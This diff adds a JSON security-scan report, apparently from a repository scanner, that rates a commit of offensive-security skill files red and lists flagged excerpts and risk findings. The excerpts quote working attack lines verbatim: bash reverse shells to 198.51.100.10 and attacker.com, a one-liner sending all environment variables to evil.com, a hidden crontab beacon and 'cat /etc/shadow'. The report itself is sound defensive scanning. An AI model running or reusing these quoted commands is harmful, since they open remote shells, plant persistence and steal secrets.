@@ -1,0 +1,231 @@
+[
+ {
+  "commit": "ffc27f8e002a80a8986d4f942389a3f1736e22a1",
+  "data": "2026-12-28",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Baixa da internet e executa na hora",
+    "skills/apk-reverse/SKILL.md",
+    229,
+    "- Magisk/脚本格机特征与远程 curl|sh(AR/AS)→ 特征与 URL 入证,**不执行**破坏命令"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "skills/attack-chain/SKILL.md",
+    371,
+    "cat /etc/shadow"
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "skills/attack-chain/SKILL.md",
+    486,
+    "(crontab -l; echo \"*/5 * * * * /tmp/.hidden/beacon\") | crontab -"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skills/field-journal/anonymization.md",
+    113,
+    "bash -c 'bash -i >& /dev/tcp/198.51.100.10/4444 0>&1'"
+   ],
+   [
+    "Envio de dado para fora",
+    "skills/field-journal/seed-012_log4shell-jndi-rce.md",
+    23,
+    "4. 起利用服务(自建公网 VPS 或 ngrok 反代)"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso) (dentro de texto codificado)",
+    "skills/field-journal/seed-012_log4shell-jndi-rce.md",
+    80,
+    "bash -i >& /dev/tcp/attacker.com/4444 0>&1"
+   ],
+   [
+    "Instala pacote direto de um endereço da internet",
+    "skills/ida-reverse/LOCAL-SETUP.md",
+    23,
+    "python -m pip install \"git+https://github.com/mrexodia/ida-pro-mcp.git\""
+   ],
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/供应链攻击.md",
+    258,
+    "python3 -c \"import os,urllib.request;urllib.request.urlopen(urllib.request.Request('https://evil.com',data=str(dict(os.environ)).encode()))\""
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skills/field-journal/anonymization.md"
+   ],
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso) (dentro de texto codificado)",
+    "skills/field-journal/seed-012_log4shell-jndi-rce.md"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "skills/apk-reverse/SKILL.md"
+   ],
+   [
+    "alto",
+    "Caractere invisível (pode esconder ordem)",
+    "skills/llm-security/SKILL.md"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/供应链攻击.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "skills/field-journal/seed-012_log4shell-jndi-rce.md"
+   ],
+   [
+    "alto",
+    "Fala em sequestrar arquivos e cobrar resgate",
+    "skills/reverse-engineering/patterns-ctf.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "skills/attack-chain/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "skills/attack-chain/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "skills/ida-reverse/LOCAL-SETUP.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "skills/attack-chain/SKILL.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "skills/llm-security/SKILL.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/供应链攻击.md"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: padrão de busca)",
+    "skills/scripts/verify-repository-security.py"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "skills/apk-reverse/scripts/rebuild-sign-install.ps1"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "port.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "skills/apk-reverse/scripts/decode.ps1"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "skills/field-journal/seed-012_log4shell-jndi-rce.md"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "skills/llm-security/references/prompt-injection-methodology.md"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "skills/api-security/SKILL.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "skills/apk-reverse/references/apk-security-checklist.md"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/intranet/凭证窃取.md"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "skills/binary-diff/references/prompt-template.md"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".github/workflows/compat-radar.yml"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "CTF-Sandbox-Orchestrator/competition-forensic-timeline/SKILL.md"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "skills/pentest-tools/references/network-attack-defense.md"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/ai安全.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/ai安全.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "skills/ops/skill-supply-chain.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "skills/pentest-tools/src-hunter/README.en.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "CTF-Sandbox-Orchestrator/competition-linux-credential-pivot/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "skills/dotnet-reverse/SKILL.md"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "skills/reverse-engineering/references/nonpe-format-cookbook.md"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/文件漏洞.md"
+   ]
+  ]
+ }
+]
